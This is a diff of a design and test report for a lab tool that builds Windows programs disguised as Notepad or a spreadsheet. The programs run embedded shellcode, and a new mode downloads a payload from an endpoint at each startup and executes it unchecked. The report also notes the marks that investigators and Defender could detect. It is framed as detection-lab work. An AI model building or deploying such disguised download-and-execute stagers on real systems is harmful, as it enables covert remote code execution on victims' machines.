+`tests/decode_probe.c` is a small C program, 38 lines, that includes `src/endpoint_decode.h` and nothing from Windows. Its `main`, line 11, reads the whole of standard input, calls `json_string_field` for the key `payload` and then `base64_decode` on lines 27 and 28, prints `FAIL` and exits with 1 when that gives nothing, and otherwise prints the payload as hex and exits with 0. So the decoder is tested without building a Windows program, on Linux and on the runner. The tests feed it 19 answers, among them a field on a deeper level, a key that stands inside another string, a capital `Payload`, a number, `null`, a list, text that is not base64, an empty field, `\u0041`, an incomplete string, a list as the document, text that is not JSON and an empty document. The 300-byte payload and the demo payload must come out unchanged.
+
+The build test looks at a program built with `--endpoint` statically: the address is in the file as UTF-16LE, `WINHTTP.dll` and `WinHttpOpen` are imported, no payload bytes and no `calc.exe` are in the file, `VirtualAlloc` and `CreateThread` are, and the line `[INFO ] The program fetches the payload from this endpoint when it starts: http://127.0.0.1:8000/payload` is printed. What the program does when it runs is not tested anywhere: **not run, the owner tests it in the lab VM.**
 
 | Test | What it verifies | Result |
 | --- | --- | --- |
@@ -562,25 +609,18 @@ The tests belong together in seven groups:
 | `test_program_holds_exactly_the_demo_payload` (2 cases) | The program holds the 296 bytes of `src/payload_demo.h` plus the closing zero exactly once | Passed |
 | `test_command_line_builds_and_reports_the_file` | The command line builds a file, prints `[ OK  ] Built <path>` and reports the file | Passed |
 | `test_command_line_reports_errors_without_traceback` | A bad file name gives exit code 2 and `[FAIL ] Filnamnet` (Swedish `[FEL  ] Filnamnet`), without a traceback | Passed |
-| `test_release_zip_holds_programs_and_matching_checksums` | The normal package holds `Anteckningar.exe`, `Kalkylark.exe` and `Readme.txt`; every value in `SHA256SUMS` is right | Passed |
+| `test_release_zip_holds_programs_and_matching_checksums` | The normal package holds `Anteckningar.exe`, `Kalkylark.exe`, `Anteckningar-endpoint.exe` and `Readme.txt`; every value in `SHA256SUMS` is right; the endpoint program holds the address as UTF-16LE and no payload | Passed |
 | `test_banner_is_the_approved_art` | Without a terminal the banner is exactly the approved 13-line art, 62 characters wide, ASCII except the author's name; the Swedish tagline is right | Passed |
 | `test_banner_is_one_line_in_a_narrow_terminal` | Width 60 gives `NorthDetect Loader v0.2.0 \| isolated lab only`; width 40 gives `NorthDetect Loader v0.2.0` | Passed |
 | `test_colour_only_in_a_terminal_that_allows_it` | With a terminal: 16 colours, true colour with `COLORTERM=truecolor`, none with `NO_COLOR` or `TERM=dumb`; the colour codes add no character to the banner | Passed |
-| `test_version_has_no_banner_and_the_help_menu_has_it` | `--version` prints one line and ends with 0; both help menus start with the usage line, contain the banner, have no colour code and end with 0; `--lang de` ends with 2 | Passed |
+| `test_version_has_no_banner_and_the_help_menu_has_it` | `--version` prints one line and ends with 0; both help menus start with the usage line, contain the banner, have no colour code, end with 0 and name `--endpoint ENDPOINT`; `--lang de` ends with 2 | Passed |
 | `test_demo_payload_bytes_are_the_bytes_of_the_header` | `demo_payload_bytes()` gives the 296 bytes of the header | Passed |
 | `test_reference_endpoint_answers_with_json` | `/payload` is JSON with only the field `payload`, base64 of the demo payload; `/` tells 296 bytes; another path is 404; the request is logged | Passed |
-| `test_endpoint_payload_is_the_json_field` | `endpoint_payload()` returns the demo payload from the reference endpoint | Passed |
-| `test_endpoint_errors_are_reported`, case 1 | Status 404 gives its own `BuildError` | Passed |
-| `test_endpoint_errors_are_reported`, case 2 | Text that is not JSON gives its own `BuildError` | Passed |
-| `test_endpoint_errors_are_reported`, case 3 | A field missing gives its own `BuildError` | Passed |
-| `test_endpoint_errors_are_reported`, case 4 | A list instead of an object gives its own `BuildError` | Passed |
-| `test_endpoint_errors_are_reported`, case 5 | A number in the field `payload` gives its own `BuildError` | Passed |
-| `test_endpoint_errors_are_reported`, case 6 | A field that is not base64 gives its own `BuildError` | Passed |
-| `test_endpoint_errors_are_reported`, case 7 | An empty payload gives its own `BuildError` | Passed |
-| `test_endpoint_that_cannot_be_reached_is_reported` | A closed port gives "kunde inte nås" | Passed |
-| `test_endpoint_must_be_http_and_needs_requests` | `ftp://` is refused with `[FEL  ]` in Swedish; without `requests` the message names the package | Passed |
-| `test_endpoint_cannot_be_combined_with_payload_or_reference` | `--endpoint` with `--payload` and with `--reference` both end with exit code 2 before any request, and nothing is built | Passed |
-| `test_builds_with_the_payload_from_the_endpoint` | A program built with `--endpoint` holds exactly the bytes the endpoint gave, and the line `[ OK  ] Payload from the endpoint ...: 48 bytes` is printed | Passed |
+| `test_json_field_and_base64_are_decoded` (19 cases) | `tests/decode_probe.c` gives the right bytes for a field on any level and `None` for every bad answer: a capital `Payload`, a number, `null`, a list, not base64, empty, one stray character, `\u0041`, an incomplete string, no JSON, empty document | Passed, on Linux and on the runner |
+| `test_every_byte_of_a_payload_survives_the_endpoint_answer` | A 300-byte payload and the demo payload come out of `tests/decode_probe.c` unchanged | Passed, on Linux and on the runner |
+| `test_endpoint_address_is_checked_before_building` (7 cases) | `ftp://`, no host, a port that is not a number, whitespace, a quotation mark, a non-ASCII host and an address over 2048 characters give exit code 2 with their own message, and nothing is built | Passed |
+| `test_endpoint_cannot_be_combined_with_payload_or_reference` | `--endpoint` with `--payload` and with `--reference` both end with exit code 2, and nothing is built | Passed |
+| `test_builds_a_program_that_fetches_the_payload_when_it_starts` | A program built with `--endpoint` holds the address as UTF-16LE, imports `WINHTTP.dll`, holds no payload bytes and no `calc.exe`, has `VirtualAlloc` and `CreateThread`, and the `[INFO ]` line names the address | Passed. The program itself: **not run** |
 | `test_builds_with_an_icon` | The pixel data of an icon you give yourself is in the program | Passed |
 | `test_builds_a_reference_program_without_payload` (2 cases) | The reference program has no shellcode, no `VirtualAlloc`, `VirtualFree` or `CreateThread`, and is marked `Reference build: no payload` | Passed |
 | `test_builds_the_interface_probe` | `ui_probe.exe` builds as a console program | Passed |
@@ -592,10 +632,10 @@ That removing the text editor changed no program was shown in another way too: t
 
 ## Part 6: `endpoint_server.py`
 
-A reference endpoint for the lab, 104 lines, on Python's standard library only. It answers exactly what `--endpoint` expects, so the lab and the tests have an endpoint to fetch from. It imports `build_loader` for its help texts, `report()`, `language_of()` and `MenuFormatter`.
+A reference endpoint for the lab, 109 lines, on Python's standard library only. It answers exactly what the endpoint program expects, so the lab and the tests have an endpoint to ask. Its default address is `build_loader.ENDPOINT_URL` (line 27): `--host` and `--port` take their defaults from it. The endpoint program in the package asks exactly that address, so `Readme.txt` of the package says: start `python endpoint_server.py` on the same machine first (Python 3), then start `Anteckningar-endpoint.exe`. Without the endpoint the window opens and nothing else happens. It imports `build_loader` for its help texts, `report()`, `language_of()` and `MenuFormatter`.
 
-- `SERVER_TEXT` (line 24): the texts of the four arguments in two languages.
-- `make_handler(payload)` (line 42): makes the request handler for one payload. Both answers are made once, before the server starts: `document` is `{"payload": "<the payload in base64>"}` and `start` is the description of the endpoint with the SHA-256 of the payload. `do_GET` (line 49) looks the path up in a table with two entries:
+- `SERVER_TEXT` (line 29): the texts of the four arguments in two languages.
+- `make_handler(payload)` (line 47): makes the request handler for one payload. Both answers are made once, before the server starts: `document` is `{"payload": "<the payload in base64>"}` and `start` is the description of the endpoint with the SHA-256 of the payload. `do_GET` (line 54) looks the path up in a table with two entries:
 
 | Request | Answer |
 | --- | --- |
@@ -603,9 +643,9 @@ A reference endpoint for the lab, 104 lines, on Python's standard library only. 
 | `GET /payload` | `{"payload": "<the payload in base64>"}`; by default the 296 bytes of the demo payload |
 | Any other path | Status 404 with `{"error": "not found"}` |
 
-  Every answer is sent as `application/json; charset=utf-8` with its `Content-Length`. Every request, also the ones with 404, is logged with `build_loader.report()` (line 57) as `[INFO ] <client address> GET <path> <status>`. The handler's own `log_message` does nothing, so nothing is written twice.
-- `serve(host, port, payload)` (line 65): returns a `ThreadingHTTPServer` on `host:port` with that handler. The server is not started; the caller runs `serve_forever()`.
-- `main(argv)` (line 70): reads `--lang` before argparse, makes standard output line-buffered (line 74), so the log also appears at once in a file, and takes `--host` (default `127.0.0.1`), `--port` (default 8000), `--payload file.bin` and `--lang`. With `--payload` the file must exist, or `[FAIL ] The payload file does not exist: <path>` is printed and the exit code is 2; without it `build_loader.demo_payload_bytes()` gives the demo payload. Then `serve()` makes the server, one start line is printed, `[ OK  ] Endpoint http://127.0.0.1:8000/payload serves 296 bytes. Ctrl+C stops it.`, and `serve_forever()` runs until Ctrl+C. The server is closed in `finally`, and the exit code is 0.
+  Every answer is sent as `application/json; charset=utf-8` with its `Content-Length`. Every request, also the ones with 404, is logged with `build_loader.report()` (line 57) as `[INFO ] <client address> GET <path> <status>`, before the answer is sent. The handler's own `log_message` (line 64) does nothing, so nothing is written twice.
+- `serve(host, port, payload)` (line 70): returns a `ThreadingHTTPServer` on `host:port` with that handler. The server is not started; the caller runs `serve_forever()`.
+- `main(argv)` (line 75): reads `--lang` before argparse, makes standard output line-buffered (line 79), so the log also appears at once in a file, and takes `--host` (default `127.0.0.1`), `--port` (default 8000), `--payload file.bin` and `--lang`. With `--payload` the file must exist, or `[FAIL ] The payload file does not exist: <path>` is printed and the exit code is 2; without it `build_loader.demo_payload_bytes()` gives the demo payload. Then `serve()` makes the server, one start line is printed, `[ OK  ] Endpoint http://127.0.0.1:8000/payload serves 296 bytes. Ctrl+C stops it.`, and `serve_forever()` runs until Ctrl+C. The server is closed in `finally`, and the exit code is 0.
 
 **Security note.** The endpoint has no check of who asks: everybody who reaches the port gets the payload. The default `--host 127.0.0.1` binds it to the machine itself; for a virtual machine on another host, `--host` must be the lab network's address of this machine, and then the endpoint should run in the isolated lab only, and be stopped after the test. The server speaks plain HTTP.
 
@@ -617,7 +657,9 @@ What the code does to deserve trust, and where the trust ends:
 | --- | --- | --- |
 | File name | Pattern of allowed characters, 40 characters, no device names | The folder of `--out` is not restricted |
 | Skin | Must be one of two names | None open |
-| Payload | The builder copies `src/payload_demo.h` as `payload.h`, writes the bytes of a payload file of one's own as a C array, or the bytes an endpoint answered with (`--endpoint`: status 200, JSON, base64, at most 16 MiB). `--endpoint` cannot be combined with `--payload` or `--reference`, checked before any request | **The content is never checked. Any bytes given are embedded and executed**, and with `--endpoint` the endpoint decides what. Build only with payloads you generated yourself and understand, and with an endpoint you run yourself |
+| Payload | The builder copies `src/payload_demo.h` as `payload.h` or writes the bytes of a payload file of one's own as a C array | **The content is never checked. Any bytes given are embedded and executed.** Build only with payloads you generated yourself and understand |
+| Endpoint address (`--endpoint`) | Checked before anything is built: `http://` or `https://`, a host, a port that is a number, ASCII only, no whitespace, quotation marks or backslashes, at most 2048 characters. Cannot be combined with `--payload` or `--reference` | The address only. What the endpoint answers is never checked by the builder |
+| The endpoint program's fetch | One `GET` with WinHTTP when the program starts; status 200 wanted, at most 16 MiB read, timeouts of 5, 5, 10 and 10 seconds; the User-Agent `NorthDetect Loader/0.2.0` is all that is sent; `https` with an untrusted certificate fails; a bad answer gives no code that runs | **The endpoint decides what runs behind the window, every time the program starts.** The answer's content is never checked. Nothing that fails is reported to the user |
 | `--reference` | Cannot be combined with a payload: `build()` refuses it | A reference version has no payload at all |
 | Icon | Your own must exist; otherwise the skin's own icon is used, and it must exist | An invalid icon makes `windres` fail, which is reported |
 | Manifest | Written by the builder from a validated name and the version | No input of its own |
@@ -634,10 +676,32 @@ These are known and documented, and not changed, because the owner asked for a c
 2. The thread's result (1 on failure) is never read. A failed payload is silent.
 3. `main()` catches every exception around `gui()`. A programming error in the window is reported as "the window could not be opened".
 4. The command line overwrites an existing output file without asking. The window asks.
-5. The builder does not check what a payload is. A file named with `--payload` is embedded even if it is not shellcode. Naming a private file there puts its bytes into the built program. Whoever changes `src/payload_demo.h` does the same to every build without `--payload` and without `--endpoint`, and whatever an endpoint answers with `--endpoint` goes into the built program. The request to the endpoint is plain HTTP unless the address starts with `https://`, and the builder does not check who answers.
+5. The builder does not check what a payload is. A file named with `--payload` is embedded even if it is not shellcode. Naming a private file there puts its bytes into the built program. Whoever changes `src/payload_demo.h` does the same to every build without `--payload` and without `--endpoint`. With `--endpoint` the program runs whatever the endpoint answers, every time it starts; the program does not check who answers, and the request is plain HTTP unless the address starts with `https://`. The program then has `WINHTTP.dll` in its import table and the address as a UTF-16 string: two new marks for detection. Which name Defender gives it is not known: it was not run.
 6. The menu commands are always enabled, also when there is nothing to undo, cut or copy. They then do nothing.
 7. The scale factor is read once, when the program starts. A window moved to a screen with another scale keeps its first size.
 8. The window class name `DecoyLoaderWindow` and the version information's block language (US English) are small marks that an investigator can find.
 9. The builder's window, its dialogs and the error messages are in Swedish, and so are the built windows. The command line is English by default and Swedish with `--lang sv`.
-10. The demonstration programs ran once on Windows, by the owner on 2026-12-15: both opened Calculator; nothing else of that run was reported. The payload tests have not been run on Windows. What passed on a GitHub Windows runner on 2026-12-15 is the reference programs, the interface test and 34 of the 43 tests. The look on a real screen and other DPI scales than 96 are not seen.
-11. `--endpoint` was tested against the reference endpoint on the loopback address with plain HTTP only: an endpoint on another machine, and `https` with a certificate of its own, are not run. The builder's window has no field for an endpoint; `--endpoint` is for the command line only.
+10. The demonstration programs ran once on Windows, by the owner on 2026-12-15: both opened Calculator; nothing else of that run was reported. The payload tests have not been run on Windows. What passed on a GitHub Windows runner on 2026-12-15, run 49618635680, is 52 tests: the reference programs, the interface test and the 20 decoder tests among them. The look on a real screen and other DPI scales than 96 are not seen.
+11. The endpoint program has not been run, neither on Windows nor on Linux. The owner decided on 2026-12-15 that it does not run on GitHub's runner; the workflow `windows-endpoint.yml` is prepared and has not run. Not run: the owner tests it in the lab VM. So an endpoint on another machine, `https`, and the fetch against anything but the reference endpoint's answer format are not verified. The builder's window has no field for an endpoint; `--endpoint` is for the command line only.
+
+## Part 7: `src/endpoint_decode.h`
+
+190 lines of plain C, no Windows call, so they can be compiled and tested on Linux too. Only an endpoint program includes the file. Four functions:
+
+### `json_read_string(text, length, position, out_length)` (line 19)
+
+Reads the JSON string that starts at `text[*position]`, a quotation mark, and returns its characters in a new buffer: without the quotation marks and with the escapes resolved. `\"`, `\\` and `\/` become `"`, `\` and `/`. Every other escape, among them `\u`, gives `NULL`: the field shall hold base64, and base64 needs no escapes. A string without an end gives `NULL` too. The buffer starts at 32 bytes and doubles when needed. `*position` stands after the closing quotation mark.
+
+### `json_string_field(text, length, key, out_length)` (line 69)
+
+The value of the first key `key` on any level of the document. It walks from string to string: every string is read whole, so a key that stands inside another value is not taken for a key (line 74). After a string it skips whitespace and looks for a colon: with a colon the string was a key (line 86), without one it was a value and the walk goes on. For the wanted key, the next thing that is not whitespace must be a quotation mark (line 98): a number, `null` or a list as value gives `NULL`. For another key its value is skipped (line 95). The name of the key is compared with `memcmp`, so `Payload` is not `payload`. The file's own comment says what this is: a shortcut for the answers this lab gives, in `{"payload": "<base64>"}` form; upgrade to a real JSON parser if the answers get more complicated.
+
+### `base64_value(c)` (line 107)
+
+One base64 character to its six bits: `A` to `Z` 0 to 25, `a` to `z` 26 to 51, `0` to `9` 52 to 61, `+` 62, `/` 63, anything else -1.
+
+### `base64_decode(text, length, out_length)` (line 130)
+
+Turns the base64 text into bytes. Whitespace and line breaks are skipped (line 142). `=` sets `padded` (line 146): padding may be absent, but a character after the padding is refused (line 149). Any other character that is not base64 is refused (line 154). Four characters give three bytes (lines 159 to 162); what is left at the end gives one or two bytes, and one stray character is refused (line 167). Zero bytes at the end is refused (line 182): the result must have at least one byte. The buffer is `length / 4 * 3 + 4` bytes, always enough.
+
+**Security note.** None of the four functions runs anything or writes anywhere. Their limits are the limits of the JSON reader above: they read exactly one field and refuse everything that is not plain base64. The bytes they return are run by `run_payload()` without any further check, so the endpoint decides what runs.
